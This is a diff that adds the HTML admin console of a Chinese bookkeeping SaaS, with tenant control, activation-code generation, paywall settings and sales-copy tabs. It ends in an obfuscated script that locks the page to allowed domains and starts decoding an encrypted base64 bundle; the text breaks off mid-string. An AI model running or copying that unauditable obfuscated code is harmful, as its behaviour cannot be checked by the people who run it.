@@ -1,0 +1,624 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="robots" content="noindex, nofollow">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover" />
+  <meta name="robots" content="noindex, nofollow" />
+  <title>金算盘 Pro · 制作者总控后台（Super Admin）</title>
+  <link rel="icon" type="image/png" href="./icons/favicon.png" />
+  <style>
+    :root {
+      --navy-950: #060E1B;
+      --navy-900: #0B172A;
+      --navy-800: #0F1E36;
+      --navy-700: #162B4D;
+      --gold-500: #D4A648;
+      --gold-400: #E5BC63;
+      --gold-300: #FDE6A4;
+      --gold-600: #B3862D;
+      --surface: #F1F5F9;
+      --card: #FFFFFF;
+      --text: #0F172A;
+      --sub: #475569;
+      --muted: #64748B;
+      --border: #E2E8F0;
+      --ok: #059669;
+      --warn: #D97706;
+      --danger: #DC2626;
+      --info: #2563EB;
+      --radius: 14px;
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "PingFang SC", "Microsoft YaHei", "Segoe UI", Roboto, sans-serif;
+      background: var(--surface);
+      color: var(--text);
+      line-height: 1.55;
+      min-height: 100vh;
+    }
+    .num { font-variant-numeric: tabular-nums; font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; }
+    .hidden { display: none !important; }
+
+    /* Login Gate */
+    .login-wrap {
+      min-height: 100vh;
+      display: flex; align-items: center; justify-content: center;
+      padding: 20px;
+      background: radial-gradient(circle at 80% 20%, rgba(212,166,72,.22), transparent 45%),
+                  linear-gradient(155deg, var(--navy-950), var(--navy-900) 55%, var(--navy-700));
+    }
+    .login-card {
+      width: 100%; max-width: 420px;
+      background: #FFF; border-radius: 20px; padding: 32px 28px;
+      box-shadow: 0 28px 70px rgba(6,14,27,.45);
+      border-top: 4px solid var(--gold-500);
+    }
+    .brand-row { display: flex; align-items: center; gap: 12px; margin-bottom: 18px; }
+    .brand-icon {
+      width: 44px; height: 44px; border-radius: 12px;
+      background: linear-gradient(135deg, var(--gold-300), var(--gold-500), var(--gold-600));
+      color: var(--navy-950); font-weight: 900; font-size: 20px;
+      display: flex; align-items: center; justify-content: center;
+      box-shadow: 0 6px 16px rgba(212,166,72,.35);
+    }
+    .login-card h1 { font-size: 20px; font-weight: 800; color: var(--navy-900); }
+    .login-card p.sub { font-size: 13px; color: var(--muted); }
+    .field { margin-bottom: 14px; }
+    .field label { display: block; font-size: 12.5px; font-weight: 700; color: var(--sub); margin-bottom: 5px; }
+    .field input, .field select, .field textarea {
+      width: 100%; padding: 10px 12px; border: 1px solid #CBD5E1; border-radius: 10px;
+      font-size: 14px; color: var(--text); background: #F8FAFC; outline: none; font-family: inherit;
+    }
+    .field input:focus, .field select:focus, .field textarea:focus {
+      border-color: var(--gold-500); background: #FFF; box-shadow: 0 0 0 3px rgba(212,166,72,.15);
+    }
+
+    /* Buttons */
+    .btn {
+      display: inline-flex; align-items: center; justify-content: center; gap: 6px;
+      padding: 9px 16px; border-radius: 10px; font-size: 13.5px; font-weight: 700;
+      border: 1px solid transparent; cursor: pointer; transition: all .18s; white-space: nowrap;
+    }
+    .btn:disabled { opacity: .55; cursor: not-allowed; }
+    .btn-gold {
+      background: linear-gradient(135deg, #F3CF7A, var(--gold-500));
+      color: var(--navy-950); box-shadow: 0 4px 12px rgba(212,166,72,.32);
+    }
+    .btn-gold:hover:not(:disabled) { transform: translateY(-1px); box-shadow: 0 6px 18px rgba(212,166,72,.45); }
+    .btn-navy { background: var(--navy-800); color: var(--gold-300); }
+    .btn-navy:hover:not(:disabled) { background: var(--navy-700); }
+    .btn-outline { background: #FFF; color: var(--text); border-color: #CBD5E1; }
+    .btn-outline:hover:not(:disabled) { border-color: var(--gold-500); color: var(--navy-900); }
+    .btn-ok { background: #ECFDF5; color: #047857; border-color: #A7F3D0; }
+    .btn-warn { background: #FFFBEB; color: #B45309; border-color: #FDE68A; }
+    .btn-danger { background: #FEF2F2; color: #B91C1C; border-color: #FECACA; }
+    .btn-sm { padding: 5px 10px; font-size: 12px; border-radius: 8px; }
+    .btn-xs { padding: 3px 8px; font-size: 11.5px; border-radius: 6px; }
+
+    /* Shell */
+    .topbar {
+      position: sticky; top: 0; z-index: 40;
+      background: var(--navy-900); color: #FFF;
+      border-bottom: 2px solid var(--gold-500);
+      padding: 12px 20px;
+      display: flex; align-items: center; justify-content: space-between; gap: 12px; flex-wrap: wrap;
+    }
+    .topbar-left { display: flex; align-items: center; gap: 12px; }
+    .topbar-title { font-size: 16px; font-weight: 800; color: var(--gold-300); }
+    .topbar-sub { font-size: 12px; color: #94A3B8; }
+    .topbar-right { display: flex; align-items: center; gap: 8px; flex-wrap: wrap; }
+
+    .container { max-width: 1320px; margin: 0 auto; padding: 20px; }
+
+    /* Tabs */
+    .tabs {
+      display: flex; gap: 8px; flex-wrap: wrap; margin-bottom: 20px;
+      background: #FFF; padding: 8px; border-radius: 14px; border: 1px solid var(--border);
+    }
+    .tab-btn {
+      flex: 1; min-width: 150px; padding: 10px 14px; border: none; border-radius: 10px;
+      background: transparent; color: var(--sub); font-size: 14px; font-weight: 700;
+      cursor: pointer; transition: all .18s;
+    }
+    .tab-btn:hover { background: #F8FAFC; color: var(--navy-900); }
+    .tab-btn.active { background: var(--navy-900); color: var(--gold-300); box-shadow: 0 4px 12px rgba(11,23,42,.2); }
+
+    /* KPI Strip */
+    .kpi-grid { display: grid; grid-template-columns: repeat(6, 1fr); gap: 12px; margin-bottom: 20px; }
+    .kpi-card {
+      background: #FFF; border: 1px solid var(--border); border-radius: var(--radius);
+      padding: 16px; position: relative; overflow: hidden;
+    }
+    .kpi-card::before {
+      content: ""; position: absolute; top: 0; left: 0; right: 0; height: 3px;
+      background: var(--kpi-accent, var(--gold-500));
+    }
+    .kpi-label { font-size: 12px; color: var(--muted); font-weight: 600; }
+    .kpi-val { font-size: 26px; font-weight: 800; color: var(--navy-900); margin-top: 4px; }
+    .kpi-sub { font-size: 11.5px; color: var(--muted); margin-top: 2px; }
+
+    /* Panel & Table */
+    .panel {
+      background: #FFF; border: 1px solid var(--border); border-radius: var(--radius);
+      padding: 20px; margin-bottom: 18px;
+    }
+    .panel-head {
+      display: flex; align-items: center; justify-content: space-between; gap: 12px;
+      flex-wrap: wrap; margin-bottom: 16px; padding-bottom: 12px; border-bottom: 1px solid #F1F5F9;
+    }
+    .panel-head h2 { font-size: 16px; font-weight: 800; color: var(--navy-900); }
+    .toolbar { display: flex; gap: 8px; flex-wrap: wrap; align-items: center; }
+    .toolbar input, .toolbar select {
+      padding: 8px 12px; border: 1px solid #CBD5E1; border-radius: 9px; font-size: 13px; background: #F8FAFC;
+    }
+
+    .table-wrap { overflow-x: auto; }
+    table { width: 100%; border-collapse: collapse; font-size: 13px; min-width: 960px; }
+    th {
+      text-align: left; padding: 10px 12px; background: #F8FAFC;
+      color: var(--sub); font-weight: 700; border-bottom: 1px solid var(--border); white-space: nowrap;
+    }
+    td { padding: 12px; border-bottom: 1px solid #F1F5F9; vertical-align: top; }
+    tr:hover td { background: #FAFCFF; }
+
+    .badge {
+      display: inline-block; padding: 2px 8px; border-radius: 999px; font-size: 11.5px; font-weight: 700; white-space: nowrap;
+    }
+    .b-gold { background: rgba(212,166,72,.2); color: #926510; }
+    .b-green { background: #ECFDF5; color: #047857; }
+    .b-red { background: #FEF2F2; color: #B91C1C; }
+    .b-blue { background: #EFF6FF; color: #1D4ED8; }
+    .b-amber { background: #FFFBEB; color: #B45309; }
+    .b-gray { background: #F1F5F9; color: #475569; }
+
+    .actions-row { display: flex; gap: 5px; flex-wrap: wrap; }
+
+    /* Grids */
+    .grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 18px; }
+    .grid-3 { display: grid; grid-template-columns: repeat(3, 1fr); gap: 14px; }
+    .grid-4 { display: grid; grid-template-columns: repeat(4, 1fr); gap: 12px; }
+
+    .code-box {
+      background: #0B172A; color: #FDE6A4; border-radius: 12px; padding: 14px;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      font-size: 13px; line-height: 1.7; max-height: 220px; overflow-y: auto;
+      white-space: pre-wrap; word-break: break-all; margin: 12px 0;
+    }
+
+    .copy-card {
+      background: #F8FAFC; border: 1px solid var(--border); border-radius: 12px; padding: 16px;
+      display: flex; flex-direction: column;
+    }
+    .copy-card h3 { font-size: 15px; font-weight: 800; color: var(--navy-900); margin-bottom: 8px; }
+    .copy-card textarea {
+      width: 100%; min-height: 185px; padding: 10px; border: 1px solid #CBD5E1; border-radius: 10px;
+      font-size: 13px; line-height: 1.65; color: var(--text); background: #FFF; resize: vertical;
+      margin-bottom: 10px; font-family: inherit;
+    }
+
+    /* Switch row */
+    .switch-row {
+      display: flex; align-items: center; justify-content: space-between;
+      padding: 12px 14px; background: #F8FAFC; border: 1px solid var(--border); border-radius: 10px;
+      margin-bottom: 10px;
+    }
+    .switch-row label { font-size: 13.5px; font-weight: 700; color: var(--navy-900); }
+    .switch-row small { display: block; font-size: 12px; color: var(--muted); }
+    .switch-row input[type="checkbox"] { width: 20px; height: 20px; accent-color: var(--navy-900); cursor: pointer; }
+
+    /* Modal */
+    .modal-mask {
+      position: fixed; inset: 0; z-index: 90;
+      background: rgba(6,14,27,.62); backdrop-filter: blur(4px);
+      display: flex; align-items: center; justify-content: center; padding: 16px;
+    }
+    .modal-box {
+      width: 100%; max-width: 540px; max-height: 90vh; overflow-y: auto;
+      background: #FFF; border-radius: 18px; padding: 24px;
+      box-shadow: 0 24px 60px rgba(6,14,27,.4);
+    }
+    .modal-head {
+      display: flex; align-items: center; justify-content: space-between;
+      padding-bottom: 12px; margin-bottom: 16px; border-bottom: 1px solid var(--border);
+    }
+    .modal-head h3 { font-size: 17px; font-weight: 800; color: var(--navy-900); }
+    .modal-close {
+      background: none; border: none; font-size: 22px; color: var(--muted); cursor: pointer; line-height: 1;
+    }
+    .modal-foot { display: flex; justify-content: flex-end; gap: 10px; margin-top: 18px; }
+
+    /* Toast */
+    .toast-box {
+      position: fixed; top: 18px; right: 18px; z-index: 120;
+      display: flex; flex-direction: column; gap: 8px; max-width: 360px;
+    }
+    .toast {
+      padding: 11px 16px; border-radius: 12px; font-size: 13.5px; font-weight: 600;
+      color: #FFF; background: var(--navy-900); box-shadow: 0 10px 28px rgba(0,0,0,.22);
+      border-left: 4px solid var(--gold-500);
+    }
+    .toast.ok { border-left-color: #10B981; }
+    .toast.err { border-left-color: #EF4444; background: #7F1D1D; }
+
+    @media (max-width: 1080px) {
+      .kpi-grid { grid-template-columns: repeat(3, 1fr); }
+      .grid-2, .grid-3, .grid-4 { grid-template-columns: 1fr; }
+    }
+    @media (max-width: 640px) {
+      .kpi-grid { grid-template-columns: repeat(2, 1fr); }
+      .container { padding: 12px; }
+      .panel { padding: 14px; }
+    }
+  </style>
+</head>
+<body>
+  <div id="toast-box" class="toast-box"></div>
+
+  <!-- 1. Founder Login View -->
+  <section id="login-view" class="login-wrap">
+    <div class="login-card">
+      <div class="brand-row">
+        <div class="brand-icon">总</div>
+        <div>
+          <h1>金算盘 Pro · 制作者总控后台</h1>
+          <p class="sub">客户试用管控 · 激活码(卡密)工厂 · 全局收费配置</p>
+        </div>
+      </div>
+
+      <form id="sa-login-form">
+        <div class="field">
+          <label for="sa-user">制作者管理员账号</label>
+          <input id="sa-user" type="text" value="founder" autocomplete="username" required />
+        </div>
+        <div class="field">
+          <label for="sa-pass">制作者总控密码</label>
+          <input id="sa-pass" type="password" placeholder="请输入制作者密码" autocomplete="current-password" required />
+        </div>
+        <div class="field">
+          <label for="sa-api">云端接口地址（默认已直连 Supabase 云端）</label>
+          <input id="sa-api" type="url" value="https://dvwgitdlfkemcdcvijfh.supabase.co/functions/v1/api" required />
+        </div>
+        <button id="sa-login-btn" type="submit" class="btn btn-gold" style="width:100%;padding:12px;font-size:15px;">
+          🔐 登录制作者总控台
+        </button>
+      </form>
+      <p style="margin-top:14px;font-size:12px;color:#64748B;text-align:center;">
+        本页仅限软件制作者私密收藏，请勿分享给外部客户。登录后可在「全局配置」修改总控密码。
+      </p>
+    </div>
+  </section>
+
+  <!-- 2. Main Super-Admin Cockpit -->
+  <div id="app-view" class="hidden">
+    <header class="topbar">
+      <div class="topbar-left">
+        <div class="brand-icon" style="width:36px;height:36px;font-size:16px;">总</div>
+        <div>
+          <div class="topbar-title">金算盘 Pro · 制作者商业总控台</div>
+          <div class="topbar-sub" id="sa-status-line">已连接云端总控中心</div>
+        </div>
+      </div>
+      <div class="topbar-right">
+        <a class="btn btn-outline btn-sm" style="background:rgba(255,255,255,.1);color:#FFF;border-color:rgba(212,166,72,.4)" href="./index.html" target="_blank">打开客户系统</a>
+        <a class="btn btn-outline btn-sm" style="background:rgba(255,255,255,.1);color:#FFF;border-color:rgba(212,166,72,.4)" href="./intro.html" target="_blank">打开宣传页</a>
+        <button id="btn-refresh-all" class="btn btn-gold btn-sm" type="button">🔄 刷新云端数据</button>
+        <button id="btn-logout" class="btn btn-danger btn-sm" type="button">退出登录</button>
+      </div>
+    </header>
+
+    <main class="container">
+      <!-- KPI Cards -->
+      <div class="kpi-grid">
+        <div class="kpi-card" style="--kpi-accent:#2563EB">
+          <div class="kpi-label">真实注册客户</div>
+          <div class="kpi-val num" id="kpi-total">0</div>
+          <div class="kpi-sub">不含 DEMO2026 演示号</div>
+        </div>
+        <div class="kpi-card" style="--kpi-accent:#059669">
+          <div class="kpi-label">有效付费客户</div>
+          <div class="kpi-val num" id="kpi-paid" style="color:#059669">0</div>
+          <div class="kpi-sub">个人 / 团队 / 旗舰版</div>
+        </div>
+        <div class="kpi-card" style="--kpi-accent:#D4A648">
+          <div class="kpi-label">3天试用中</div>
+          <div class="kpi-val num" id="kpi-trial" style="color:#B45309">0</div>
+          <div class="kpi-sub">潜在转化跟进池</div>
+        </div>
+        <div class="kpi-card" style="--kpi-accent:#DC2626">
+          <div class="kpi-label">已到期 / 已停用</div>
+          <div class="kpi-val num" id="kpi-expired" style="color:#DC2626">0</div>
+          <div class="kpi-sub">自动只读锁单等待续费</div>
+        </div>
+        <div class="kpi-card" style="--kpi-accent:#7C3AED">
+          <div class="kpi-label">全平台累计单据</div>
+          <div class="kpi-val num" id="kpi-records">0</div>
+          <div class="kpi-sub">含废料收货 + 电子库存</div>
+        </div>
+        <div class="kpi-card" style="--kpi-accent:#0F1E36">
+          <div class="kpi-label">激活码库存</div>
+          <div class="kpi-val num" id="kpi-codes">0 / 0</div>
+          <div class="kpi-sub">未用 / 已核销卡密</div>
+        </div>
+      </div>
+
+      <!-- Tab Navigation -->
+      <div class="tabs" role="tablist">
+        <button class="tab-btn active" data-tab="tenants" type="button">🏢 客户总览与精准控停</button>
+        <button class="tab-btn" data-tab="codes" type="button">🔑 激活码 (卡密) 工厂</button>
+        <button class="tab-btn" data-tab="settings" type="button">⚙️ 收费弹窗与全局开关</button>
+        <button class="tab-btn" data-tab="marketing" type="button">📣 闲鱼 / 微信卖货文案助手</button>
+      </div>
+
+      <!-- TAB 1: Tenants Management -->
+      <section id="tab-tenants" class="tab-panel">
+        <div class="panel">
+          <div class="panel-head">
+            <h2>客户企业列表（支持按单家延期、改配额、一键停用/恢复）</h2>
+            <div class="toolbar">
+              <input id="ten-search" type="search" placeholder="搜索公司名 / 邀请码 / 电话..." />
+              <select id="ten-filter">
+                <option value="all">全部状态</option>
+                <option value="paid">仅看正式付费</option>
+                <option value="trial">仅看试用中</option>
+                <option value="expired">仅看已到期/停用</option>
+              </select>
+              <button id="btn-create-tenant" class="btn btn-gold" type="button">➕ 代客开户（微信/闲鱼收款直开）</button>
+            </div>
+          </div>
+
+          <div class="table-wrap">
+            <table>
+              <thead>
+                <tr>
+                  <th>企业名称 &amp; 邀请码</th>
+                  <th>老板账号 &amp; 联系</th>
+                  <th>行业模式</th>
+                  <th>当前套餐 &amp; 配额</th>
+                  <th>到期时间 &amp; 状态</th>
+                  <th>使用活跃度</th>
+                  <th>精准操作</th>
+                </tr>
+              </thead>
+              <tbody id="tenants-tbody">
+                <tr><td colspan="7" style="text-align:center;padding:30px;color:#64748B">正在加载云端客户列表...</td></tr>
+              </tbody>
+            </table>
+          </div>
+        </div>
+      </section>
+
+      <!-- TAB 2: Activation Codes Factory -->
+      <section id="tab-codes" class="tab-panel hidden">
+        <div class="grid-2">
+          <div class="panel">
+            <div class="panel-head">
+              <h2>⚡ 批量生成激活码（卡密）</h2>
+            </div>
+            <form id="code-gen-form">
+              <div class="grid-2">
+                <div class="field">
+                  <label for="cg-plan">套餐档位</label>
+                  <select id="cg-plan">
+                    <option value="monthly">30天体验月卡（1店 / 2人 · ¥29）</option>
+                    <option value="personal">个体档口版（1店 / 2人 · ¥199/年）</option>
+                    <option value="team" selected>团队多店版（3店 / 6人 · ¥580/年）</option>
+                    <option value="enterprise">旗舰定制版（99店 / 200人）</option>
+                  </select>
+                </div>
+                <div class="field">
+                  <label for="cg-days">授权时长</label>
+                  <select id="cg-days">
+                    <option value="3">3 天（延长试用体验）</option>
+                    <option value="30">30 天（体验月卡）</option>
+                    <option value="90">90 天（季卡）</option>
+                    <option value="365" selected>365 天（年卡 · 主力推荐）</option>
+                    <option value="36500">100 年（本地长期授权）</option>
+                  </select>
+                </div>
+              </div>
+              <div class="grid-3">
+                <div class="field">
+                  <label for="cg-count">生成数量 (1~100)</label>
+                  <input id="cg-count" type="number" min="1" max="100" value="10" required />
+                </div>
+                <div class="field">
+                  <label for="cg-stores">门店上限（留空按套餐）</label>
+                  <input id="cg-stores" type="number" min="1" placeholder="默认" />
+                </div>
+                <div class="field">
+                  <label for="cg-users">账号上限（留空按套餐）</label>
+                  <input id="cg-users" type="number" min="1" placeholder="默认" />
+                </div>
+              </div>
+              <div class="field">
+                <label for="cg-note">批次备注（方便对账，例如「闲鱼年卡第1批」）</label>
+                <input id="cg-note" type="text" placeholder="闲鱼/微信收款发码批次" />
+              </div>
+              <button id="cg-submit-btn" type="submit" class="btn btn-gold" style="width:100%;padding:11px;">
+                🔑 立即批量生成卡密
+              </button>
+            </form>
+          </div>
+
+          <div class="panel">
+            <div class="panel-head">
+              <h2>📋 本次生成结果（一键粘贴到闲鱼自动发货）</h2>
+            </div>
+            <p style="font-size:13px;color:#64748B;">生成后可直接复制纯卡密（每行一个，完美适配闲鱼/淘宝自动发货插件），或复制带操作指引的发客文案。</p>
+            <div id="latest-codes-box" class="code-box">尚未生成新批次，点击左侧按钮立即批量出码...</div>
+            <div style="display:flex;gap:10px;flex-wrap:wrap;">
+              <button id="btn-copy-raw-codes" class="btn btn-navy" type="button" disabled>📋 复制全部纯卡密（每行一个）</button>
+              <button id="btn-copy-delivery-msg" class="btn btn-outline" type="button" disabled>💬 复制首条发客话术</button>
+            </div>
+          </div>
+        </div>
+
+        <div class="panel">
+          <div class="panel-head">
+            <h2>激活码台账（支持筛选与随时作废未核销卡密）</h2>
+            <div class="toolbar">
+              <input id="code-search" type="search" placeholder="搜索卡密 / 备注 / 核销公司..." />
+              <select id="code-filter">
+                <option value="all">全部状态</option>
+                <option value="unused">仅看未使用</option>
+                <option value="used">仅看已核销</option>
+                <option value="revoked">仅看已作废</option>
+              </select>
+            </div>
+          </div>
+          <div class="table-wrap">
+            <table>
+              <thead>
+                <tr>
+                  <th>激活码 (卡密)</th>
+                  <th>套餐 / 时长 / 配额</th>
+                  <th>状态</th>
+                  <th>批次备注</th>
+                  <th>核销客户 &amp; 时间</th>
+                  <th>操作</th>
+                </tr>
+              </thead>
+              <tbody id="codes-tbody">
+                <tr><td colspan="6" style="text-align:center;padding:24px;color:#64748B">正在加载...</td></tr>
+              </tbody>
+            </table>
+          </div>
+        </div>
+      </section>
+
+      <!-- TAB 3: Global Settings & Paywall Config -->
+      <section id="tab-settings" class="tab-panel hidden">
+        <div class="grid-2">
+          <div class="panel">
+            <div class="panel-head">
+              <h2>⚙️ 客户到期收费弹窗 &amp; 平台全局设置</h2>
+            </div>
+            <form id="settings-form">
+              <div class="field">
+                <label for="set-wechat">你的收款/客服微信号（客户试用满3天弹窗里会直接显示）</label>
+                <input id="set-wechat" type="text" placeholder="例如：xww_199" />
+              </div>
+              <div class="field">
+                <label for="set-qq">你的 QQ 客服号（选填，将与微信号一起显示在续费与找回密码弹窗）</label>
+                <input id="set-qq" type="text" placeholder="例如：3047736605" />
+              </div>
+              <div class="field">
+                <label for="set-phone">你的联系电话（选填）</label>
+                <input id="set-phone" type="text" placeholder="例如：138-xxxx-xxxx" />
+              </div>
+              <div class="field">
+                <label for="set-pricing">收费标准公示文案（显示在客户续费激活弹窗中）</label>
+                <textarea id="set-pricing" rows="3"></textarea>
+              </div>
+              <div class="field">
+                <label for="set-trial-days">新注册客户默认免费试用天数</label>
+                <input id="set-trial-days" type="number" min="1" max="365" value="3" />
+              </div>
+
+              <div class="switch-row">
+                <div>
+                  <label for="set-allow-reg">开放外部客户自主注册（3天免费试用）</label>
+                  <small>关闭后，登录页隐藏注册入口，仅支持你自己在后台「代客开户」。</small>
+                </div>
+                <input id="set-allow-reg" type="checkbox" checked />
+              </div>
+
+              <div class="switch-row">
+                <div>
+                  <label for="set-show-demo">登录页展示「一键体验 DEMO2026」按钮</label>
+                  <small>方便同行先点进去体验；若不想让客户进公共演示库，可随时关闭。</small>
+                </div>
+                <input id="set-show-demo" type="checkbox" checked />
+              </div>
+
+              <div class="field" style="margin-top:16px;padding-top:14px;border-top:1px dashed #CBD5E1;">
+                <label for="set-new-pass">修改制作者总控密码（留空表示不修改，建议首次登录后立即修改）</label>
+                <input id="set-new-pass" type="password" placeholder="至少6位新密码（留空则保持原密码）" />
+              </div>
+
+              <button id="btn-save-settings" type="submit" class="btn btn-gold" style="width:100%;padding:12px;">
+                💾 保存全局设置并全网立即生效
+              </button>
+            </form>
+          </div>
+
+          <div class="panel">
+            <div class="panel-head">
+              <h2>👀 客户到期后看到的「付费拦截弹窗」实时预览</h2>
+            </div>
+            <div style="border:2px solid #D4A648;border-radius:16px;padding:22px;background:#FFF;">
+              <div style="display:flex;align-items:center;gap:10px;margin-bottom:12px;">
+                <span style="font-size:24px;">🔒</span>
+                <div>
+                  <div style="font-size:17px;font-weight:800;color:#0B172A;">3天免费试用已到期</div>
+                  <div style="font-size:12.5px;color:#64748B;">您的历史账本数据默认保留 90 天且可随时查看导出，续费后立即恢复开单！</div>
+                </div>
+              </div>
+              <div style="background:#FFFBEB;border:1px solid #FDE68A;border-radius:10px;padding:12px;font-size:13px;color:#92400E;margin-bottom:12px;" id="preview-pricing">
+                30天体验月卡 ¥29（1店2号） · 个体档口版 ¥199/年（首发早鸟价，1店2号） · 团队多店版 ¥580/年（3店6号，超额可按账号加购） · 旗舰私有部署 ¥1,980起
+              </div>
+              <div style="background:#F8FAFC;border:1px solid #E2E8F0;border-radius:10px;padding:12px;font-size:13.5px;margin-bottom:14px;">
+                <div>📱 购买激活码请联系微信：<strong id="preview-wechat" style="color:#0B172A">待设置</strong></div>
+                <div id="preview-qq-row" style="margin-top:4px;display:none;">💬 官方 QQ 客服：<strong id="preview-qq" class="num"></strong></div>
+                <div id="preview-phone-row" style="margin-top:4px;display:none;">📞 咨询电话：<strong id="preview-phone"></strong></div>
+              </div>
+              <div style="display:flex;gap:8px;">
+                <input type="text" disabled value="JP-TEAM-365D-XXXX-XXXX" style="flex:1;padding:9px 12px;border:1px solid #CBD5E1;border-radius:9px;background:#F1F5F9;font-family:monospace;" />
+                <button type="button" class="btn btn-gold" disabled>立即核销解锁</button>
+              </div>
+            </div>
+            <p style="margin-top:14px;font-size:12.5px;color:#64748B;line-height:1.7;">
+              💡 <strong>为什么用「到期只读 + 激活码核销」而不是关停整个服务器？</strong><br />
+              因为每位客户都有独立租户和独立到期日。某位试用客户 3 天到期不付费，系统会自动仅锁定他那一家的新增/修改权限，绝对不影响已经交钱的其他老板正常做生意！客户历史数据还在，想继续记账时自然会买月卡（¥29）或年卡激活码。
+            </p>
+          </div>
+        </div>
+      </section>
+
+      <!-- TAB 4: Xianyu / WeChat Sales Copy Assistant -->
+      <section id="tab-marketing" class="tab-panel hidden">
+        <div class="panel">
+          <div class="panel-head">
+            <h2>📣 闲鱼 / 微信卖货文案助手（已自动带入你的联系方式与体验链接）</h2>
+            <button id="btn-refresh-copy" class="btn btn-outline btn-sm" type="button">🔄 同步最新配置</button>
+          </div>
+          <div class="grid-3">
+            <div class="copy-card">
+              <h3>1️⃣ 闲鱼商品标题 + 详情页文案</h3>
+              <textarea id="copy-xianyu" readonly></textarea>
+              <button class="btn btn-gold btn-sm copy-trigger" data-target="copy-xianyu" type="button">📋 一键复制闲鱼文案</button>
+            </div>
+            <div class="copy-card">
+              <h3>2️⃣ 微信同行群 / 朋友圈宣传文案</h3>
+              <textarea id="copy-wechat" readonly></textarea>
+              <button class="btn btn-navy btn-sm copy-trigger" data-target="copy-wechat" type="button">📋 一键复制微信文案</button>
+            </div>
+            <div class="copy-card">
+              <h3>3️⃣ 客户买激活码后的标准发货话术</h3>
+              <textarea id="copy-deliver" readonly></textarea>
+              <button class="btn btn-ok btn-sm copy-trigger" data-target="copy-deliver" type="button">📋 一键复制发货模板</button>
+            </div>
+          </div>
+        </div>
+      </section>
+    </main>
+  </div>
+
+  <!-- Modal Container -->
+  <div id="modal-mask" class="modal-mask hidden">
+    <div class="modal-box">
+      <div class="modal-head">
+        <h3 id="modal-title">操作</h3>
+        <button id="modal-close" class="modal-close" type="button">&times;</button>
+      </div>
+      <div id="modal-body"></div>
+    </div>
+  </div>
+
+  <script>
+/* JinPan Pro Protected Bundle — Unauthorized copying or mirroring is prohibited */
+(function(_w){var _l=_w.location||{},_h=String(_l.hostname||'').toLowerCase(),_p=String(_l.protocol||'').toLowerCase();var _a=["amlucGFuLXByby5naXRodWIuaW8=","YXBwYXNzZXRzLmFuZHJvaWRwbGF0Zm9ybS5uZXQ=","bG9jYWxob3N0","MTI3LjAuMC4x"],_ok=(_p==='file:');for(var _j=0;!_ok&&_j<_a.length;_j++){try{if(_h===atob(_a[_j]))_ok=true;}catch(_e){}}if(!_ok){if(_w.document&&!_w.__jpLock){_w.__jpLock=1;var _r=function(){if(_w.document&&_w.document.body){_w.document.body.innerHTML='<div style="font-family:system-ui,-apple-system,sans-serif;max-width:460px;margin:72px auto;padding:28px;border:1px solid #e2e8f0;border-radius:14px;text-align:center;background:#fff"><h2 style="color:#0f1e36;margin:0 0 10px">非官方镜像站点</h2><p style="color:#64748b;font-size:14px;line-height:1.7">检测到当前域名未经授权，为保障账本与资金安全，请使用官方入口访问。</p><a href="https://jinpan-pro.github.io/" style="display:inline-block;margin-top:12px;padding:10px 22px;background:#0f1e36;color:#fde6a4;border-radius:10px;text-decoration:none;font-weight:700">前往金算盘 Pro 官方入口</a></div>';}};if(_w.document.readyState==='loading')_w.document.addEventListener('DOMContentLoaded',_r);else _r();}return;}var _b=atob('iZblWD+lncYQcJUkLUijpCST5QY/tZbQDTSKJhdV2OFhRP8dOX+LghvpvVAN9OOKH3DBKDNSpYY6z+YYU5zvwFQXa3xqcEbJf8A0Ega2MOMsAGcMZW9UmEDfHjwCggm6XiZDoxtKHn9/gn3pKNUIdn0UP8d8KCQkLsclyQnzKgkOX3TAqzYdXZq8W+bo3kpnshZpzKopSkqbsEz//NBcPaL/H7CJ3zc9t19znoIlOEyQ8Enh16syOLwAXaj/D1AwvuCHt7yslE7WZIm9vknGbPvJrpbt74kJ3G/DurQXkSbj/pl5k9avg+gRrw29Rovv+IO/T+K11tauXe0alXetw9LKvxk2uJrZHz6QfX9ch+Q4lOhTLu+N1kEpw2lvTJf7NX3ccUc7oqgskM04b5/AoC5B8A1MHOT+JtT5DU75ttwLWT4GfX8ZmUz/UyokhwG2cw4pCSNlS45A7AI8OZBWuWg+APdSXGR7cd0rmEOrZ0JBK0e9Jhdlay6TOdwJ5nkOAQsawrM6EUfE8E7o/sBAbL8zdMm+IANcwKdI6dTXXH7pxH+duf8LAptpNM3RLylE1qwqp5zIBji9RTfd0Sx6Eo3jpJnu8NMMkHeYuYQHjC654ZCv08rhIIcgkaH9J7wVwIW8QuOwxMCyerJbiGG/ytS32ibClOj1omqhXIlmqsfin/RTL+vU8iNawDYHRcjxcbDMZwKeqPgsBeFOPR6Z6Etkwj8dXe7peYN4yYQ7JnaWlAhhQCuptiDU5RFE+bnUUgC10rX1iXrXOvGr0XuMTrAHbGx8ZFaKQe4MMWfDXje5+pQrr5e1qvt//krkG24POzQF50FbJD7re+9U5Ry8l7uVqiE72PwO0tpY4/nWW3OjCXPD9mFD33lXxRUtRpeJJBiGMXU5c0OjCxebzCEpLr7EZZmg4AYcgnMtwJ04ExGOxLjMvLZR0yH2a1TmlH32dA1QAwMNQtk4J8HXrgCLMvHq0DFURSFgGeE4nHM8Lz84KGm0SVsbfxj56hH3arfFxJ7kWS6ozolZtAeB67oiZMVVZYvcJF4qi+01OhdegpknZd41CFi7p36UtQRJ+qmYUXLFMhlTqvkqz+4IUKb3h09XNQJZfVGEW/4JDzS6Det4RGldLHwun1vuDik0jBfzZCMTvk9YNHIUgjjZGOEnA2I0Eu9CBixqLt1wnRP2NV8BTzCR+3FOCY35N6P/1llvsANljuNnS17C4Aq7/M5JKOa5HqSZwTgovVU1wpF8bk/RpwaqmJpjcMQOf5jNL3gQhJj/yLP2mEmZNpq59lTAbePFsIrt4sFRgSLCuvFD3nXwpZ9ih9a9spQN10uYfarX2K+OJtiO5er6SKBOmi/5x9iA9R98qv7fHyKdb2JLib5xxKgBOK6Fyhptz3JlBJCoS2bRJFxUuOljkPkCTqbkhh90jiUeRKWtK+XhGFCm94dJFzQfajYd0jT1EWMunwiwYm4hC2khGdkJ9AI8LpdZ9CF7